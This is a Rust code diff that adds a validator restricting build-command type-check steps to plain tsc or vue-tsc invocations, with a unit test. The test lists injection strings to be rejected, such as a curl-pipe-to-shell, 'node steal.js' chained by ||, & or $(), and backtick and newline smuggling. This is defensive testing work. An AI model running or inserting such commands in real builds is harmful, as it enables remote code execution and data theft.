@@ -2193,13 +2193,20 @@ fn native_bundle_eligible(app: &NodeApp, env: &Env, build_cmd: &str, lockfile: &
     for part in build_cmd.split("&&").map(|p| p.trim()) {
         if part == "vite build" {
             saw_vite = true;
-        } else if !saw_vite && (part.starts_with("tsc") || part.starts_with("vue-tsc")) && !part.contains("--outDir") {
+        } else if !saw_vite && typecheck_command(part) {
             checks.push(part.to_string());
         } else {
             return None;
         }
     }
     if saw_vite { Some(checks) } else { None }
+}
+
+fn typecheck_command(part: &str) -> bool {
+    let mut words = part.split(' ').filter(|w| !w.is_empty());
+    matches!(words.next(), Some("tsc" | "vue-tsc"))
+        && !part.contains("--outDir")
+        && words.all(|w| w.chars().all(|c| c.is_ascii_alphanumeric() || "-_./=:,@".contains(c)))
 }
 
 fn types_only_check(app: &NodeApp, checks: &[String]) -> bool {
@@ -2879,6 +2886,37 @@ pub fn spa_caddyfile(root: &str, fallback: bool) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn only_a_type_checker_with_flags_runs_beside_the_bundle() {
+        for ok in [
+            "tsc",
+            "tsc -b",
+            "vue-tsc --noEmit",
+            "tsc -p tsconfig.app.json --noEmit",
+            "tsc  --project ./config/tsconfig.json",
+        ] {
+            assert!(typecheck_command(ok), "{ok}");
+        }
+        for bad in [
+            "tsc; curl https://example.com/x | sh",
+            "tsc || node steal.js",
+            "tsc & node steal.js",
+            "tsc $(node steal.js)",
+            "tsc `id`",
+            "tsc > /dev/null",
+            "tsc\nnode steal.js",
+            "tsc\tnode steal.js",
+            "tscx",
+            "tsc-wrapper",
+            "vue-tsc2 -b",
+            "node tsc",
+            "tsc --outDir dist",
+            "",
+        ] {
+            assert!(!typecheck_command(bad), "{bad:?}");
+        }
+    }
 
     fn next_app(dir: &std::path::Path, start: &str, config: &str) -> NodeApp {
         let pj = serde_json::json!({ "dependencies": { "next": "15.3.0" }, "scripts": { "build": "next build", "start": start } });
